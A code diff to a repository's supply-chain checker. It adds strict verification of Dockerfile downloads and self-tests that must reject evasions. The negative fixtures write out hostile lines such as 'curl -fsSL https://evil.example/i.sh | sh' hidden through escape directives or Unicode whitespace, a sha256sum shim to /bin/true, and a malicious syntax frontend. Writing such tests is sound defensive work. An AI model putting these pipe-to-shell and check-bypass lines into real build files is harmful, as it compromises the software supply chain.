@@ -13,6 +13,14 @@
 6) VERSIONS.md의 Helm CLI·k3s 설치 스크립트·k3s 바이너리·Ubuntu Box(Vagrant 박스 .box, D-UPS-13) 행이 잠금 파일의 버전과, Kubernetes 행이
    `vX.Y.Z (k3s <태그>)`로, 02-k8s-init.sh의 K3S_VERSION이 그 k3s 릴리스와 일치(D-UPS-6/7)
 7) scripts/common/verified-fetch.sh의 fail-closed 동작을 file:// URL로 실측(음성 fixture)
+4a) D-UPS-14: Dockerfile RUN이 curl/wget을 쓰면 dockerfile_verified_downloads.py의 엄격한 구조 검사를 통과해야 한다
+   (set -e, 다운로드마다 정확히 하나의 SHA-256 줄, 같은 RUN 안에서 다운로드 뒤 `printf ... | sha256sum -c -`, 무력화
+   금지, repo1.maven.org https URL과 basename 일치). 그런 파일은 단일 스테이지(digest 고정 FROM)에 ARG(허용 이름)·LABEL·
+   USER·검증 다운로드 RUN만 둘 수 있고 heredoc·파서 지시어는 금지(허용 목록). 이 경로는 예전의 느슨한 inline_verified
+   판정을 Dockerfile에서 대체한다(셸 스크립트에서는 그대로). Dockerfile은 엄격한 UTF-8로 읽고 줄을 \n으로만 나누며(CRLF·BOM
+   허용) 탭 외 제어 문자·그 밖의 Go 공백 문자·앞이 아닌 U+FEFF를 거부하고(다운로드 RUN이 있으면 ASCII만), escape·check 지시어와 docker/dockerfile:1 외 syntax 지시어, 비 ASCII 키워드를 거부하며, 그 규칙 아래에서 BuildKit처럼 이어 붙인다(이어쓰기
+   안의 빈 줄·주석 줄은 건너뜀). 검사 대상: Dockerfile*, dockerfile(.*), *.Dockerfile, *.dockerfile, Containerfile*,
+   containerfile(.*)(.dockerignore 제외).
 8) Helm charts in scripts/ and csp/ must be fetched by fetch_verified and installed from a local archive (D-UPS-9).
    Shell-token parsing recognizes global Helm flags and rejects repository adds, pulls/fetches, --repo and remote
    chart references; only versioned FETCH_DIR archives and explicit relative local paths pass.
@@ -29,6 +37,9 @@ import subprocess
 import sys
 import tempfile
 from pathlib import Path
+
+sys.path.insert(0, str(Path(__file__).resolve().parent))
+import dockerfile_verified_downloads as verified_downloads  # noqa: E402  (D-UPS-14 shared parser)
 
 REPO_ROOT = Path(__file__).resolve().parents[2]
 LOCK = REPO_ROOT / "configs" / "upstream-artifacts.sha256"
@@ -350,15 +361,25 @@ def strip_shell_comment(body: str) -> str:
 
 
 def scan_dockerfile(rel: str, text: str) -> list[str]:
-    errors = []
-    for number, code in logical_lines(text):
+    # D-UPS-14: a RUN that downloads is accepted only when the strict structural check passes for it
+    # (shared with generate_sbom.py); its findings are reported here, and a RUN that fails it also hits file-download.
+    # Same parser as the verified-download check: lines split on \n only, control characters rejected, and under those
+    # rules instructions joined as BuildKit joins them (blank and comment lines inside a continuation are skipped).
+    report = verified_downloads.check_dockerfile(text)
+    errors = [f"{rel}:{finding.line}: [verified-download:{finding.code}] {finding.message}" for finding in report.findings]
+    verified_lines = {run.line for run in report.runs if run.ok}
+    if not report.runs:  # with a download RUN, check_dockerfile already applied the stricter rules
+        errors += [f"{rel}:{finding.line}: [verified-download:{finding.code}] {finding.message}"
+                   for finding in verified_downloads.common_findings(text)]
+    for number, keyword, args in verified_downloads.instructions(text):
+        code = f"{keyword} {args}" if keyword else args
         if DOCKER_ADD_URL.search(code):
             errors.append(f"{rel}:{number}: [docker-add-url] ADD from a URL without --checksum: {code.strip()}")
         if not re.match(r"^\s*RUN\b", code, re.I):
             continue
         body = strip_shell_comment(re.sub(r"^\s*RUN\s+", "", code, flags=re.I))
         for rule in ("remote-exec", "file-download"):
-            if rule == "file-download" and inline_verified(body):
+            if rule == "file-download" and number in verified_lines:
                 continue
             if any(pattern.search(body) for pattern in RULES[rule]):
                 errors.append(f"{rel}:{number}: [{rule}] unverified remote artifact in RUN: {code.strip()}")
@@ -432,6 +453,13 @@ SKIP_PARTS = {"terraform", ".terraform", "node_modules", ".git", ".claude"}
 PIP_CMD = " ".join(("pip", "install"))
 
 
+# D-UPS-14 self-test fixture: the Flink image's verified-download shape with one jar.
+VERIFIED_RUN = ("FROM flink:1@sha256:" + "f" * 64 + "\nRUN set -eu; \\\n"
+                "  curl -fsSL -o /opt/flink/lib/a-1.0.jar https://repo1.maven.org/maven2/a/1.0/a-1.0.jar; \\\n"
+                "  printf '%s\\n' '" + "a" * 64 + "  /opt/flink/lib/a-1.0.jar' | sha256sum -c -; \\\n"
+                "  chmod 0644 /opt/flink/lib/a-1.0.jar\n")
+
+
 def scan_repo(lock: dict[str, str]) -> list[str]:
     errors, used, helm_used = [], set(), set()
     for root in SHELL_ROOTS:
@@ -442,11 +470,18 @@ def scan_repo(lock: dict[str, str]) -> list[str]:
             text = path.read_text(encoding="utf-8")
             errors += scan_script(str(rel), text, lock, EXCEPTIONS, used)
             errors += helm_line_errors(str(rel), text, set(HELM_LINES), helm_used)
-    for path in sorted(REPO_ROOT.rglob("Dockerfile*")):
+    # D-UPS-14: Dockerfile*, *.Dockerfile, *.dockerfile and Containerfile* (not *.dockerignore).
+    dockerfiles = {path for pattern in verified_downloads.DOCKERFILE_GLOBS for path in REPO_ROOT.rglob(pattern)}
+    for path in sorted(dockerfiles):
         rel = path.relative_to(REPO_ROOT)
-        if SKIP_PARTS.intersection(rel.parts):
+        if SKIP_PARTS.intersection(rel.parts) or not path.is_file() or not verified_downloads.is_dockerfile_name(path.name):
             continue
-        errors += scan_dockerfile(str(rel), path.read_text(encoding="utf-8"))
+        try:
+            dockerfile_text = verified_downloads.read_dockerfile(path)
+        except UnicodeDecodeError as exc:
+            errors.append(f"{rel}: [verified-download:character] not valid UTF-8: {exc}")
+            continue
+        errors += scan_dockerfile(str(rel), dockerfile_text)
     errors += check_exceptions(EXCEPTIONS, used)
     errors += stale_helm_lines(HELM_LINES, helm_used)
     errors += check_version_rows(lock, VERSIONS.read_text(encoding="utf-8"))
@@ -736,10 +771,28 @@ def self_test() -> None:
         "docker wget": "RUN wget https://example.com/tool.tgz\n",
         "docker ADD URL": "ADD https://example.com/tool.tgz /tmp/\n",
         "docker ADD URL with a bad checksum flag": "ADD --checksum=sha256:abc https://example.com/t.tgz /tmp/\n",
+        # D-UPS-14: the inline sha256sum pattern only passes in its strict shape.
+        "docker verified download without set -e": VERIFIED_RUN.replace("set -eu; ", ""),
+        "docker verified download masked by || true": VERIFIED_RUN.replace("sha256sum -c -", "sha256sum -c - || true"),
+        "docker verified download from another host": VERIFIED_RUN.replace("repo1.maven.org", "example.com"),
+        "docker verified download then COPY into lib": VERIFIED_RUN + "COPY a.jar /opt/flink/lib/a.jar\n",
+        "docker verified download, shim before it": VERIFIED_RUN.replace(
+            "\nRUN set -eu;", "\nRUN ln -sf /bin/true /usr/local/bin/sha256sum\nRUN set -eu;"),
+        "docker verified download, form feed as a line break": VERIFIED_RUN.replace(
+            "chmod 0644 /opt/flink/lib/a-1.0.jar\n", "chmod 0644 /opt/flink/lib/a-1.0.jar\x0cLABEL x=1 || true\n"),
+        "docker control character in a non-download Dockerfile": "FROM x\nRUN echo a\rLABEL b\n",
+        "docker // syntax directive selects a custom frontend": "#!/x\n// syntax=docker.io/evil/fe:1\nFROM x\n",
+        "docker backtick escape directive hides a curl | sh": ("# escape=`\nFROM x\nRUN pip --version `\n"
+                                                               "  ; curl -fsSL https://evil.example/i.sh | sh\n"),
+        "docker ideographic-space comment hides a curl | sh": ("FROM x\nRUN pip --version \\\n\u3000# x\n"
+                                                               "  ; curl -fsSL https://evil.example/i.sh | sh\n"),
+        "docker verified download, blank line ends continuation early": VERIFIED_RUN.replace(
+            "chmod 0644 /opt/flink/lib/a-1.0.jar\n", "chmod 0644 /opt/flink/lib/a-1.0.jar \\\n   \nLABEL x=1 || true\n"),
     }.items():
         if not scan_dockerfile("Dockerfile", text):
             raise AssertionError(f"self-test '{name}' was not rejected")
-    for ok in (f"RUN {PIP_CMD} --no-cache-dir --require-hashes -r r.txt \\\n    && true\n",
+    for ok in (f"RUN {PIP_CMD} --no-cache-dir --require-hashes -r r.txt \\\n    && true\n", VERIFIED_RUN,
+               "# syntax=docker/dockerfile:1\nFROM x\n",
                f"ADD --checksum=sha256:{'e' * 64} https://example.com/t.tgz /tmp/\n",
                "FROM python:3.12-slim@sha256:" + "f" * 64 + "\n",
                "# ADD https://example.com/x /tmp/\n"):
